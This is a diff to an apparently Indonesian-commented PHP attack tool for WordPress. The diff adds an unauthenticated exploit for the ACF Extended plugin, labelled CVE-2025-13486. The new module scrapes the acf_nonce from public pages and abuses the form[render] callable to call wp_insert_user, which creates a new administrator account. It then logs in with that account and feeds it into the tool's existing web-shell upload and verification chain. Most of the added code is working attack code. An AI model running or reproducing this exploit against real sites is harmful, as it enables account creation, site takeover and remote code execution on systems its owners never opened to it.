@@ -14,7 +14,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '2.3.0');
+define('BBHX_VERSION', '2.4.0');
 
 $G = [
     'color' => true,
@@ -237,6 +237,7 @@ function probe_plugin_files($slug) {
         'elementor-pro'      => ['elementor-pro.php'],  // Elementor Pro
         'forminator'         => ['forminator.php'],
         'ninja-forms-uploads' => ['file-uploads.php'],
+        'acf-extended'       => ['acf-extended.php'],
     ];
     return $map[$slug] ?? [];
 }
@@ -444,6 +445,7 @@ function vuln_db() {
             ['slug' => 'elementor-pro',    'max' => '4.2.1',  'title' => 'Elementor Pro Form File Upload: file kosong di index 0 bikin validasi return -> upload .php unauth', 'cve' => 'CVE-2026-32475', 'type' => 'Upload -> RCE'],
             ['slug' => 'forminator',       'max' => '1.56.1', 'title' => 'Forminator custom form: forged Select record -> upload .php unauth',                    'cve' => 'CVE-2026-15748', 'type' => 'Upload -> RCE'],
             ['slug' => 'ninja-forms-uploads', 'max' => '3.3.26', 'title' => 'Ninja Forms File Uploads: POST temp-name (image_jpg) dipakai mentah -> traversal/ekstensi bypass unauth', 'cve' => 'CVE-2026-0740', 'type' => 'Upload -> RCE'],
+            ['slug' => 'acf-extended',     'max' => '0.9.1.1', 'title' => 'ACF Extended: form[render] callable -> call_user_func_array(wp_insert_user) = bikin admin unauth', 'cve' => 'CVE-2025-13486', 'type' => 'Auth Bypass -> RCE'],
         ],
     ];
 }
@@ -1662,6 +1664,72 @@ function try_ninjaforms(Http $h, $shellName, $knownPatched = false, $version = n
     return null;
 }
 
+// ------------------------------------------------------------------ ACF Extended (CVE-2025-13486)
+/**
+ * Nonce 'acf_nonce' + versi ACF dari inline script `acf.data = {...}` di halaman yg nge-render form ACF/ACF Extended.
+ * Format (ACF_Assets::print_footer_scripts): {"admin_url":...,"ajaxurl":...,"nonce":"<10 hex>","acf_version":"X.Y.Z",...}
+ */
+function acfe_parse_nonce($html) {
+    if (preg_match('/"nonce":"([a-f0-9]{8,16})","acf_version":"([^"]+)"/', (string) $html, $m)) {
+        return ['nonce' => $m[1], 'acf_version' => $m[2]];
+    }
+    return null;
+}
+
+/** cari halaman yg bocorin acf.data.nonce (halaman dgn form ACF Extended: shortcode [acfe_form] / widget form) */
+function acfe_find_nonce(Http $h, $max = 60) {
+    foreach (bbhx_page_urls($h, $max) as $u) {
+        $r = bbhx_fetch_page($h, $u);
+        if ($r['code'] !== 200) continue;
+        $n = acfe_parse_nonce($r['body']);
+        if ($n) { $n['page'] = $u; return $n; }
+    }
+    return null;
+}
+
+/**
+ * Modul unauth ACF Extended 0.9.0.5 - 0.9.1.1 (CVE-2025-13486).
+ * Endpoint AJAX nopriv `acfe/form/render_form_ajax`: `form[render]` diterusin ke call_user_func_array() di
+ * prepare_form(); isi callable `wp_insert_user` + array $form (user_login/user_email/user_pass/role) sbg argumen
+ * -> user administrator baru dibuat tanpa login. Butuh halaman yg nge-render form ACF (nonce acf_nonce di acf.data).
+ * Verifikasi: login pakai akun baru (wp_login) -> $creds diisi buat tahap login+pasang shell.
+ */
+function try_acfextended(Http $h, &$creds = null, $knownPatched = false, $version = null) {
+    if ($knownPatched) {
+        warn('acf-extended v' . $version . ' terdeteksi -> sudah ditambal utk CVE-2025-13486 (butuh <= 0.9.1.1; >= 0.9.2 callable dari input form[render] diblok)');
+        return false;
+    }
+    $found = acfe_find_nonce($h);
+    if (!$found) {
+        warn('acf-extended: nonce acf_nonce gak ketemu di halaman mana pun (butuh page yg nge-render form ACF Extended: shortcode [acfe_form] / widget form -> acf.data.nonce)');
+        return false;
+    }
+    dbg('acf-extended: nonce=' . $found['nonce'] . ' (acf ' . $found['acf_version'] . ') dari ' . $found['page']);
+    $host = parse_url($h->base, PHP_URL_HOST) ?: 'example.com';
+    $user = 'bbhx_' . bin2hex(random_bytes(3));
+    $pass = 'Bbhx!' . bin2hex(random_bytes(5)) . 'aA1';
+    $email = $user . '@' . preg_replace('/[^A-Za-z0-9.-]/', '', $host);
+    info('acf-extended: coba bikin admin via form[render]=wp_insert_user (nonce dari ' . $found['page'] . ')...');
+    $r = $h->request($h->u('/wp-admin/admin-ajax.php'), [
+        'action'            => 'acfe/form/render_form_ajax',
+        'nonce'             => $found['nonce'],
+        'form[render]'      => 'wp_insert_user',
+        'form[user_login]'  => $user,
+        'form[user_email]'  => $email,
+        'form[user_pass]'   => $pass,
+        'form[role]'        => 'administrator',
+    ]);
+    dbg('acf-extended: HTTP ' . $r['code'] . ' len=' . strlen((string) $r['body']));
+    if (!wp_login($h, $user, $pass)) {
+        $trim = preg_replace('/\s+/', ' ', strip_tags((string) $r['body']));
+        warn('acf-extended: akun admin gagal dibuat/di-login (HTTP ' . $r['code'] . '; respons: ' . substr($trim, 0, 140) . ')');
+        return false;
+    }
+    ok('acf-extended: akun administrator baru dibuat -> ' . $user);
+    $creds = ['user' => $user, 'pass' => $pass, 'email' => $email];
+    return true;
+}
+
 // ------------------------------------------------------------------ strategi 2..5: butuh kredensial
 function try_rest_media(Http $h, $shellName) {
     $nonce = get_rest_nonce($h);
@@ -1914,12 +1982,25 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         warn('jalur ' . $m['slug'] . ' gagal (' . $m['hint'] . ')');
     }
 
-    // 2) dengan kredensial
+    // 1c) ACF Extended (CVE-2025-13486): form[render] callable -> wp_insert_user = bikin admin baru tanpa login
+    $acfeCreds = null;
+    if (isset($recon['plugins']['acf-extended'])) {
+        $ver = $recon['plugins']['acf-extended']['version'] ?? null;
+        info('acf-extended' . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba bikin admin unauth (CVE-2025-13486)...');
+        if (!try_acfextended($h, $acfeCreds, $ver !== null && version_compare($ver, '0.9.1.1', '>'), $ver)) {
+            warn('jalur acf-extended gagal (butuh halaman berisi form ACF Extended yg bocorin nonce; versi <= 0.9.1.1)');
+        }
+    }
+
+    // 2) dengan kredensial (bawaan -U/-P + akun admin hasil acf-extended kalau ada)
     $users = $opts['users'] ?: [];
     $passes = $opts['pass'] ?: [];
+    $combos = [];
+    if ($acfeCreds) $combos[] = [$acfeCreds['user'], $acfeCreds['pass']];
     if ($users && $passes) {
-        $combos = [];
         foreach ($users as $u) foreach ($passes as $p) $combos[] = [$u, $p];
+    }
+    if ($combos) {
         info('coba login + pasang shell (' . count($combos) . ' kombinasi)...');
         $themes = [];
         if (!empty($recon['themes'])) $themes = array_keys($recon['themes']);
@@ -1927,6 +2008,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
             list($u, $p) = $c;
             if (!wp_login($h, $u, $p)) { dbg("login gagal: $u/$p"); continue; }
             ok('login OK: ' . $u);
+            $src = ($acfeCreds && $u === $acfeCreds['user']) ? ' [admin baru via acf-extended]' : '';
             $attempts = [
                 ['REST media upload', function () use ($h, $shellName) { return try_rest_media($h, $shellName); }],
                 ['plugin zip upload', function () use ($h) { return try_plugin_upload($h); }],
@@ -1938,7 +2020,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
                 info("strategi: $label");
                 $url = $fn();
                 if ($url && verify_shell($h, $url)) {
-                    $shell = ['url' => $url, 'type' => $label, 'user' => $u];
+                    $shell = ['url' => $url, 'type' => $label . $src, 'user' => $u];
                     save_state($h->base, ['shell' => $shell]);
                     return $shell;
                 }
@@ -2128,7 +2210,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / acf-extended) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -2248,6 +2330,7 @@ function cmd_selftest() {
         'elementor-pro'    => ['version' => '4.2.1'],
         'forminator'       => ['version' => '1.56.1'],
         'ninja-forms-uploads' => ['version' => '3.3.26'],
+        'acf-extended'     => ['version' => '0.9.1.1'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
@@ -2335,6 +2418,20 @@ function cmd_selftest() {
         && empty($v27);
     $okNfu ? ok('nfu_parse_nonce + nfu_vectors OK (3.3.24 traversal .php, 3.3.25 .phtml, 3.3.26 .pht, 3.3.27 kosong)')
            : bad('nfu helpers: nonce/vectors salah ' . json_encode([$v24, $v25, $v26, $v27]));
+    // 10d) acf-extended: matching versi + parser nonce dari acf.data
+    $acfeHits = array_column(vuln_hits(['acf-extended' => ['version' => '0.9.1.1']], null), 'slug');
+    $acfeSafe = vuln_hits(['acf-extended' => ['version' => '0.9.2']], null);
+    $acfeSafe2 = vuln_hits(['acf-extended' => ['version' => '0.9.3']], null);
+    (in_array('acf-extended', $acfeHits) && empty($acfeSafe) && empty($acfeSafe2))
+        ? ok('vuln: acf-extended 0.9.1.1 kena, 0.9.2/0.9.3 tidak (patched)')
+        : bad('vuln: acf-extended matching versi salah');
+    $acfeSample = 'acf.data = {"admin_url":"http:\/\/x\/wp-admin\/","ajaxurl":"http:\/\/x\/wp-admin\/admin-ajax.php","nonce":"0edc65e5a2","acf_version":"6.8.13.1","wp_version":"7.2"};';
+    $an = acfe_parse_nonce($acfeSample);
+    $okAcfe = is_array($an) && ($an['nonce'] ?? '') === '0edc65e5a2' && ($an['acf_version'] ?? '') === '6.8.13.1'
+        && acfe_parse_nonce('<script>var x = {"nonce":"deadbeef01"};</script>') === null
+        && acfe_parse_nonce('') === null;
+    $okAcfe ? ok('acfe_parse_nonce OK (nonce+acf_version dari acf.data; nonce lain di halaman non-ACF di-skip)')
+            : bad('acfe_parse_nonce salah: ' . json_encode($an));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
